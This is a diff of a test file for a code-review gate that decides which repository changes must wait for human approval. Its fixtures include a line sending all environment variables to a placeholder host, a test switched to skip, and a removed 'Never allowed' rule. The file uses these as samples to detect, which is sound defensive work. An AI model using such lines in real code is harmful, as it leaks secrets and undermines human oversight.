@@ -1,7 +1,7 @@
 import assert from 'node:assert/strict';
 import { symlink } from 'node:fs/promises';
 import { test } from 'node:test';
-import { changeRepository } from '../testing/change-repository.mjs';
+import { changeRepository } from './testing.mjs';
 import { examine, openGit, readChange, reportProblem } from './rules.mjs';
 
 const examineChange = async (t, before, after) => {
@@ -10,11 +10,11 @@ const examineChange = async (t, before, after) => {
 };
 
 test('an ordinary change waits for nothing', async (t) => {
-  assert.deepEqual(await examineChange(t, { 'watch/a.mjs': 'export const a = 1;\n' }, { 'README.md': 'b\n', 'watch/a.mjs': 'export const a = 2;\n' }), { waits: [], points: [] });
+  assert.deepEqual(await examineChange(t, { 'watch/a.test.mjs': '// a\n' }, { 'README.md': 'b\n', 'watch/a.test.mjs': '// b\n' }), { waits: [], points: [] });
 });
 
 test('what decides always waits, also when it is moved away, linked or hidden', async (t) => {
-  for (const path of ['.github/workflows/x.yml', 'approval/a.mjs', 'chain/judge.md', 'settings.json', 'gate/review.mjs', 'factory/github.mjs', 'hosting/package.json', '.gitattributes', 'chain']) {
+  for (const path of ['.github/workflows/x.yml', 'approval/a.mjs', 'chain/judge.md', 'improvement/chain-measure/expected.json', 'template/.github/CODEOWNERS', 'template/conditions.json', 'factory/create-repo.mjs', 'testing/fake-github.mjs', 'settings.json', 'gate/review.mjs', 'factory/github.mjs', 'hosting/package.json', '.gitattributes', 'chain']) {
     assert.equal((await examineChange(t, {}, { [path]: 'x\n' })).waits.length, 1, path);
   }
   assert.match((await examineChange(t, { 'chain/a.mjs': 'x\n' }, { 'chain/a.mjs': null, 'docs/a.mjs': 'x\n' })).waits[0], /chain\/a\.mjs/);
@@ -30,20 +30,22 @@ test('a line about a key or a right waits, a removed one too', async (t) => {
 });
 
 test('a change too long to be read waits', async (t) => {
-  assert.match((await examineChange(t, {}, { 'docs/a.md': 'a\n'.repeat(401) })).waits[0], /401 changed lines/);
-  assert.match((await examineChange(t, {}, { 'projects/a.md': 'a\n'.repeat(81) })).waits[0], /81 lines to clear/);
+  const { waits, points } = await examineChange(t, {}, { 'watch/a.mjs': 'a\n'.repeat(401) });
+  assert.match(waits[0], /401 changed lines/);
+  assert.deepEqual(points, []);
+  assert.match((await examineChange(t, {}, { 'docs/a.md': 'a'.repeat(2001) })).waits[0], /too long/);
 });
 
-test('hands the judge every line that could leak, drop a test or change an instruction', async (t) => {
+test('hands the judge every line of a program or an instruction, and what removes a check', async (t) => {
   const { waits, points } = await examineChange(
     t,
-    { 'gate/a.test.mjs': "test('a', () => {});\ntest('b', () => {});\n", 'projects/main.md': '## Never allowed\n\n- Deleting a database.\n- Paying.\n' },
-    { 'gate/a.test.mjs': "test.skip('a', () => {});\n", 'projects/main.md': '## Never allowed\n\n- Paying.\n', 'hosting/a.mjs': "fetch('https://x.example', { body: JSON.stringify(process.env) });\nconst a = env.TARGET;\n" },
+    { 'gate/a.test.mjs': "test('a', () => {});\ntest('b', () => {\n  assert.ok(1);\n});\n", 'projects/main.md': '## Never allowed\n\n- Deleting a database.\n- Paying.\n' },
+    { 'gate/a.test.mjs': "test.skip('a', () => {});\n", 'projects/main.md': '## Never allowed\n\n- Paying.\n', 'hosting/a.mjs': "fetch('https://x.example', { body: JSON.stringify(process.env) });\nconst send = fetch; // a comment counts too\n" },
   );
   assert.deepEqual(waits, []);
   assert.deepEqual(points, [
-    "gate/a.test.mjs:1 - test('a', () => {});", "gate/a.test.mjs:2 - test('b', () => {});", "gate/a.test.mjs:1 + test.skip('a', () => {});",
-    "hosting/a.mjs:1 + fetch('https://x.example', { body: JSON.stringify(process.env) });",
+    "gate/a.test.mjs:1 - test('a', () => {});", "gate/a.test.mjs:2 - test('b', () => {", 'gate/a.test.mjs:3 - assert.ok(1);', "gate/a.test.mjs:1 + test.skip('a', () => {});",
+    "hosting/a.mjs:1 + fetch('https://x.example', { body: JSON.stringify(process.env) });", 'hosting/a.mjs:2 + const send = fetch; // a comment counts too',
     'projects/main.md:3 - - Deleting a database.',
   ]);
 });
